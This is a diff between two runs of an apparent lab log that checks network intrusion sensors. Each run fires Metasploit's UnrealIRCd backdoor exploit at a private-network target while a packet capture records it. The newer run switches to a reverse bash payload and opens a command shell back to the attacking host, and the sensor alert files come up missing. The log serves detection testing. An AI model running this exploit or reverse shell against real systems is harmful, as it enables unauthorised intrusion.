@@ -1,18 +1,23 @@
-### tcp check 10:13:45
-Device "LAB_IF=eth1" does not exist.
+### tcp check 10:44:03
+3: eth1: <BROADCAST,MULTICAST,UP,LOWER_UP> mtu 1500 qdisc fq_codel state UP group default qlen 1000
+    inet 192.168.56.10/24 scope global eth1
+       valid_lft forever preferred_lft forever
 port 21 open
 port 22 open
 port 445 open
 port 6697 open
 ### engines live
-engines on enp0s8, logs in /tmp/ids
-total 12
--rw-r--r-- 1 root root 64 Dec 26 10:13 snort-run.log
--rw-r--r-- 1 root root 67 Dec 26 10:13 suricata-run.log
--rw-r--r-- 1 root root 77 Dec 26 10:13 zeek-run.log
+nohup: failed to run command '/opt/zeek/bin/zeek': No such file or directory
+--- kernel messages
+[   26.237433] loop0: detected capacity change from 0 to 8
+[   26.964889] audit: type=1400 audit(1798281601.308:120): apparmor="STATUS" operation="profile_replace" profile="unconfined" name="/usr/lib/snapd/snap-confine" pid=949 comm="apparmor_parser"
+[   30.963276] e1000: enp0s8 NIC Link is Up 1000 Mbps Full Duplex, Flow Control: RX
+[  192.073985] e1000 0000:00:08.0 enp0s8: entered promiscuous mode
+[  206.199756] e1000 0000:00:08.0 enp0s8: left promiscuous mode
+[  267.739125] e1000 0000:00:08.0 enp0s8: entered promiscuous mode
 capture started on enp0s8 -> /tmp/netval.pcap
-2678 tcpdump -i enp0s8 -w /tmp/netval.pcap -U -s 0 -n
-### one exploit: unreal ircd backdoor 10:14:11
+2726 tcpdump -i enp0s8 -w /tmp/netval.pcap -U -s 0 -n
+### one exploit: unreal ircd backdoor 10:44:28
 [sudo] password for kali: [*] Processing /tmp/netval.rc for ERB directives.
 resource (/tmp/netval.rc)> setg RHOSTS 192.168.56.20
 RHOSTS => 192.168.56.20
@@ -24,36 +29,30 @@ resource (/tmp/netval.rc)> use exploit/unix/irc/unreal_ircd_3281_backdoor
 [*] Using configured payload cmd/linux/http/x86/meterpreter/reverse_tcp
 resource (/tmp/netval.rc)> set RPORT 6697
 RPORT => 6697
-resource (/tmp/netval.rc)> set PAYLOAD cmd/unix/reverse
-PAYLOAD => cmd/unix/reverse
+resource (/tmp/netval.rc)> set PAYLOAD cmd/unix/reverse_bash
+PAYLOAD => cmd/unix/reverse_bash
 resource (/tmp/netval.rc)> run
-[*] Started reverse TCP double handler on 192.168.56.10:4445 
+[*] Started reverse TCP handler on 192.168.56.10:4445 
 [*] 192.168.56.20:6697 - Running automatic check ("set AutoCheck false" to disable)
 [*] 192.168.56.20:6697 - Connected to 192.168.56.20:6697
-[*] 192.168.56.20:6697 - Trying to register a new IRC user: houston
+[*] 192.168.56.20:6697 - Trying to register a new IRC user: kathrine
 [+] 192.168.56.20:6697 - The target appears to be vulnerable. UnrealIRCd detected after registration
 [*] 192.168.56.20:6697 - Connected to 192.168.56.20:6697
 [*] 192.168.56.20:6697 - Sending IRC backdoor command
-[*] Exploit completed, but no session was created.
+[*] Command shell session 1 opened (192.168.56.10:4445 -> 192.168.56.20:58946) at 2026-12-26 05:45:22 -0500
+
+[-] Session manipulation failed: SIGTERM ["/usr/share/metasploit-framework/vendor/bundle/ruby/3.3.0/gems/rex-core-0.1.37/lib/rex/sync/thread_safe.rb:29:in `select'", "/usr/share/metasploit-framework/vendor/bundle/ruby/3.3.0/gems/rex-core-0.1.37/lib/rex/io/stream.rb:59:in `block in write'", "/usr/share/metasploit-framework/vendor/bundle/ruby/3.3.0/gems/rex-core-0.1.37/lib/rex/io/stream.rb:336:in `synchronize_access'", "/usr/share/metasploit-framework/vendor/bundle/ruby/3.3.0/gems/rex-core-0.1.37/lib/rex/io/stream.rb:56:in `write'", "/usr/share/metasploit-framework/lib/msf/base/sessions/command_shell.rb:683:in `shell_write'", "/usr/share/metasploit-framework/lib/msf/base/sessions/command_shell.rb:620:in `run_single'", "/usr/share/metasploit-framework/lib/msf/base/sessions/command_shell.rb:825:in `_interact_stream'", "/usr/share/metasploit-framework/lib/msf/base/sessions/command_shell.rb:801:in `block in _interact'", "/usr/share/metasploit-framework/lib/rex/ui/text/shell/history_manager.rb:37:in `with_context'", "/usr/share/metasploit-framework/lib/msf/base/sessions/command_shell.rb:800:in `_interact'", "/usr/share/metasploit-framework/lib/rex/ui/interactive.rb:53:in `interact'", "/usr/share/metasploit-framework/lib/msf/ui/console/command_dispatcher/core.rb:1763:in `cmd_sessions'", "/usr/share/metasploit-framework/lib/rex/ui/text/dispatcher_shell.rb:582:in `run_command'", "/usr/share/metasploit-framework/lib/rex/ui/text/dispatcher_shell.rb:531:in `block in run_single'", "/usr/share/metasploit-framework/lib/rex/ui/text/dispatcher_shell.rb:525:in `each'", "/usr/share/metasploit-framework/lib/rex/ui/text/dispatcher_shell.rb:525:in `run_single'", "/usr/share/metasploit-framework/lib/msf/ui/console/command_dispatcher/exploit.rb:194:in `cmd_exploit'", "/usr/share/metasploit-framework/lib/rex/ui/text/dispatcher_shell.rb:582:in `run_command'", "/usr/share/metasploit-framework/lib/rex/ui/text/dispatcher_shell.rb:531:in `block in run_single'", "/usr/share/metasploit-framework/lib/rex/ui/text/dispatcher_shell.rb:525:in `each'", "/usr/share/metasploit-framework/lib/rex/ui/text/dispatcher_shell.rb:525:in `run_single'", "/usr/share/metasploit-framework/lib/rex/ui/text/resource.rb:69:in `load_resource'", "/usr/share/metasploit-framework/lib/msf/ui/console/driver.rb:200:in `block in initialize'", "/usr/share/metasploit-framework/lib/msf/ui/console/driver.rb:199:in `each'", "/usr/share/metasploit-framework/lib/msf/ui/console/driver.rb:199:in `initialize'", "/usr/share/metasploit-framework/lib/metasploit/framework/command/console.rb:112:in `new'", "/usr/share/metasploit-framework/lib/metasploit/framework/command/console.rb:112:in `driver'", "/usr/share/metasploit-framework/lib/metasploit/framework/command/console.rb:56:in `start'", "/usr/share/metasploit-framework/lib/metasploit/framework/command/base.rb:82:in `start'", "/usr/bin/msfconsole:23:in `<main>'"]
 resource (/tmp/netval.rc)> sleep 20
-resource (/tmp/netval.rc)> sessions -l
-
-Active sessions
-===============
-
-No active sessions.
-
-resource (/tmp/netval.rc)> exit -y
 capture stopped
--rw-r--r-- 1 tcpdump tcpdump 51700 Dec 26 10:16 /tmp/netval.pcap
+-rw-r--r-- 1 tcpdump tcpdump 122966734 Dec 26 10:52 /tmp/netval.pcap
 [rsh sens try 1 rc=1: ]
 [rsh sens try 2 rc=1: ]
 [rsh sens try 3 rc=1: ]
 
-### alerts 10:17:01
-/tmp/sensor-ids.sh: line 175: /tmp/ids/alert: No such file or directory
+### alerts 10:53:06
+/tmp/sensor-ids.sh: line 185: /tmp/ids/alert: No such file or directory
 --- snort alerts: 0 lines
-/tmp/sensor-ids.sh: line 177: /tmp/ids/fast.log: No such file or directory
+/tmp/sensor-ids.sh: line 187: /tmp/ids/fast.log: No such file or directory
 --- suricata fast.log: 0 lines
 --- zeek logs
 /tmp/ids/snort-run.log
@@ -62,28 +61,28 @@ capture stopped
 --- zeek notice.log
 --- zeek http.log (first rows)
 ### frames the sensor captured
-10:14:08.452156 IP6 fe80::a00:27ff:fe1a:2b22 > ff02::2: ICMP6, router solicitation, length 16
-10:14:31.642244 IP 192.168.56.20.137 > 192.168.56.255.137: UDP, length 50
-10:14:33.642313 IP 192.168.56.20.137 > 192.168.56.255.137: UDP, length 50
-10:14:33.644687 IP 192.168.56.20.137 > 192.168.56.255.137: UDP, length 50
-10:14:35.644359 IP 192.168.56.20.137 > 192.168.56.255.137: UDP, length 50
-10:14:38.644780 IP 192.168.56.20.138 > 192.168.56.255.138: UDP, length 189
-10:14:38.645785 IP 192.168.56.20.138 > 192.168.56.255.138: UDP, length 230
-10:14:40.644307 IP 192.168.56.20.138 > 192.168.56.255.138: UDP, length 189
-10:14:42.644481 IP 192.168.56.20.138 > 192.168.56.255.138: UDP, length 189
-10:14:44.645539 IP 192.168.56.20.138 > 192.168.56.255.138: UDP, length 189
-10:14:46.646277 IP 192.168.56.20.138 > 192.168.56.255.138: UDP, length 189
-10:14:46.646848 IP 192.168.56.20.137 > 192.168.56.255.137: UDP, length 68
-10:14:48.648215 IP 192.168.56.20.137 > 192.168.56.255.137: UDP, length 68
-10:14:48.648727 IP 192.168.56.20.137 > 192.168.56.255.137: UDP, length 68
-10:14:50.649376 IP 192.168.56.20.137 > 192.168.56.255.137: UDP, length 68
-10:14:50.649377 IP 192.168.56.20.137 > 192.168.56.255.137: UDP, length 68
-10:14:52.650375 IP 192.168.56.20.137 > 192.168.56.255.137: UDP, length 68
-10:14:52.650375 IP 192.168.56.20.137 > 192.168.56.255.137: UDP, length 68
-10:14:54.650863 IP 192.168.56.20.137 > 192.168.56.255.137: UDP, length 68
-10:14:54.651283 IP 192.168.56.20.138 > 192.168.56.255.138: UDP, length 177
-10:14:54.651589 IP 192.168.56.20.138 > 192.168.56.255.138: UDP, length 230
-10:14:54.651835 IP 192.168.56.20.138 > 192.168.56.255.138: UDP, length 207
-10:15:08.361147 IP 192.168.56.10.32995 > 192.168.56.20.6697: Flags [S], seq 2903888549, win 64240, options [mss 1460,sackOK,TS val 2134559852 ecr 0,nop,wscale 9], length 0
-10:15:08.361147 IP 192.168.56.20.6697 > 192.168.56.10.32995: Flags [S.], seq 769407030, ack 2903888550, win 7240, options [mss 1460,sackOK,TS val 15133 ecr 2134559852,nop,wscale 0], length 0
-10:15:08.361147 IP 192.168.56.10.32995 > 192.168.56.20.6697: Flags [.], ack 1, win 126, options [nop,nop,TS val 2134559853 ecr 15133], length 0
+10:44:57.701215 IP 192.168.56.20.137 > 192.168.56.255.137: UDP, length 50
+10:44:59.703376 IP 192.168.56.20.137 > 192.168.56.255.137: UDP, length 50
+10:44:59.703377 IP 192.168.56.20.137 > 192.168.56.255.137: UDP, length 50
+10:45:01.705300 IP 192.168.56.20.137 > 192.168.56.255.137: UDP, length 50
+10:45:04.710072 IP 192.168.56.20.138 > 192.168.56.255.138: UDP, length 189
+10:45:04.710073 IP 192.168.56.20.138 > 192.168.56.255.138: UDP, length 230
+10:45:06.711400 IP 192.168.56.20.138 > 192.168.56.255.138: UDP, length 189
+10:45:08.715841 IP 192.168.56.20.138 > 192.168.56.255.138: UDP, length 189
+10:45:10.716950 IP 192.168.56.20.138 > 192.168.56.255.138: UDP, length 189
+10:45:12.721330 IP 192.168.56.20.138 > 192.168.56.255.138: UDP, length 189
+10:45:12.721330 IP 192.168.56.20.137 > 192.168.56.255.137: UDP, length 68
+10:45:13.534867 IP 192.168.56.10.42845 > 192.168.56.20.6697: Flags [S], seq 1268204280, win 64240, options [mss 1460,sackOK,TS val 2664461684 ecr 0,nop,wscale 9], length 0
+10:45:13.534868 IP 192.168.56.20.6697 > 192.168.56.10.42845: Flags [S.], seq 4280350874, ack 1268204281, win 7240, options [mss 1460,sackOK,TS val 10368 ecr 2664461684,nop,wscale 0], length 0
+10:45:13.534868 IP 192.168.56.10.42845 > 192.168.56.20.6697: Flags [.], ack 1, win 126, options [nop,nop,TS val 2664461685 ecr 10368], length 0
+10:45:13.536858 IP 192.168.56.20.6697 > 192.168.56.10.42845: Flags [P.], seq 1:64, ack 1, win 7240, options [nop,nop,TS val 10368 ecr 2664461685], length 63
+10:45:13.540050 IP 192.168.56.10.42845 > 192.168.56.20.6697: Flags [.], ack 64, win 126, options [nop,nop,TS val 2664461688 ecr 10368], length 0
+10:45:13.549039 IP 192.168.56.20.6697 > 192.168.56.10.42845: Flags [P.], seq 64:161, ack 1, win 7240, options [nop,nop,TS val 10372 ecr 2664461688], length 97
+10:45:13.549248 IP 192.168.56.10.42845 > 192.168.56.20.6697: Flags [.], ack 161, win 126, options [nop,nop,TS val 2664461700 ecr 10372], length 0
+10:45:14.727009 IP 192.168.56.20.137 > 192.168.56.255.137: UDP, length 68
+10:45:14.727009 IP 192.168.56.20.137 > 192.168.56.255.137: UDP, length 68
+10:45:15.303541 IP 192.168.56.10.42845 > 192.168.56.20.6697: Flags [P.], seq 1:15, ack 161, win 126, options [nop,nop,TS val 2664463453 ecr 10372], length 14
+10:45:15.303542 IP 192.168.56.20.6697 > 192.168.56.10.42845: Flags [.], ack 15, win 7226, options [nop,nop,TS val 10810 ecr 2664463453], length 0
+10:45:15.304784 IP 192.168.56.10.42845 > 192.168.56.20.6697: Flags [P.], seq 15:42, ack 161, win 126, options [nop,nop,TS val 2664463454 ecr 10810], length 27
+10:45:15.304784 IP 192.168.56.20.6697 > 192.168.56.10.42845: Flags [.], ack 42, win 7199, options [nop,nop,TS val 10811 ecr 2664463454], length 0
+10:45:15.304784 IP 192.168.56.20.6697 > 192.168.56.10.42845: Flags [P.], seq 161:1233, ack 42, win 7199, options [nop,nop,TS val 10811 ecr 2664463454], length 1072
